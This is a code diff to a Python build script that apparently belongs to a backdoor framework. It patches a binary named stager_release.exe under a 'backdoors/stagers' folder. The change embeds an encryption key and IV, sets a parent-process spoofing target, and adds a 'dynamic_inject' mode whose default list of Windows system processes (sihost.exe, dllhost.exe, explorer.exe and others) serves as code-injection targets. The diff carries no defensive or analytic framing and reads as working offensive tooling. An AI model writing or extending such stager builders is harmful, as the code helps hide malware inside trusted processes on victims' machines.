@@ -70,6 +70,28 @@ def compile_cargo(label: str) -> bool:
     shutil.copy2(exe, dest)
     return True
 
+def _encode_candidates(names: list) -> bytes:
+    """Pack a list of process names into a null-separated, double-null terminated
+    512-byte blob for the STAGERCFG candidates field."""
+    blob = b""
+    for name in names:
+        encoded = name.encode("utf-8") + b"\x00"
+        if len(blob) + len(encoded) + 1 > 512:
+            break  # leave room for double-null terminator
+        blob += encoded
+    blob += b"\x00"  # double-null terminator
+    return blob.ljust(512, b"\x00")[:512]
+
+# Default candidate list used when stager variant is dynamic_inject and no
+# inject_candidates key is present in the build config.
+_DEFAULT_CANDIDATES = [
+    "RuntimeBroker.exe",
+    "sihost.exe",
+    "ctfmon.exe",
+    "dllhost.exe",
+    "explorer.exe",
+]
+
 def patch_stager(cfg: dict) -> bool:
     section("Patch Stager Config")
     src = ROOT / "backdoors" / "stagers" / "stager_release.exe"
@@ -82,16 +104,28 @@ def patch_stager(cfg: dict) -> bool:
     if idx == -1:
         err("STAGERCFG magic not found in stager binary.")
         return False
-    key           = cfg["key"].encode().ljust(32, b'\x00')[:32]
-    iv            = cfg["iv"].encode().ljust(16,  b'\x00')[:16]
-    inject_target = cfg.get("stager_inject_target", r"C:\Windows\System32\sihost.exe").encode().ljust(64, b'\x00')[:64]
-    ppid_proc     = cfg.get("stager_ppid_proc",     "explorer.exe").encode().ljust(64, b'\x00')[:64]
+    key       = cfg["key"].encode().ljust(32, b'\x00')[:32]
+    iv        = cfg["iv"].encode().ljust(16,  b'\x00')[:16]
+    ppid_proc = cfg.get("stager_ppid_proc", "explorer.exe").encode().ljust(64, b'\x00')[:64]
     buf = bytearray(data)
     pos = idx + len(magic)
-    buf[pos:pos + 32] = key;           pos += 32
-    buf[pos:pos + 16] = iv;            pos += 16
-    buf[pos:pos + 64] = inject_target; pos += 64
-    buf[pos:pos + 64] = ppid_proc
+    buf[pos:pos + 32] = key; pos += 32
+    buf[pos:pos + 16] = iv;  pos += 16
+
+    # dynamic_inject struct layout: key | iv | ppid_proc(64) | candidates(512)
+    # All other stager variants:    key | iv | inject_target(64) | ppid_proc(64)
+    stager_variant = cfg.get("component_stager", "").strip()
+    if stager_variant == "dynamic_inject":
+        buf[pos:pos + 64] = ppid_proc; pos += 64
+        raw_candidates = cfg.get("inject_candidates", _DEFAULT_CANDIDATES)
+        candidates = _encode_candidates(raw_candidates)
+        buf[pos:pos + 512] = candidates
+    else:
+        inject_target = cfg.get("stager_inject_target",
+                                r"C:\Windows\System32\sihost.exe").encode().ljust(64, b'\x00')[:64]
+        buf[pos:pos + 64] = inject_target; pos += 64
+        buf[pos:pos + 64] = ppid_proc
+
     src.write_bytes(bytes(buf))
     stager_name = cfg.get("stager_filename", "").strip()
     if stager_name and stager_name != "stager_release.exe":
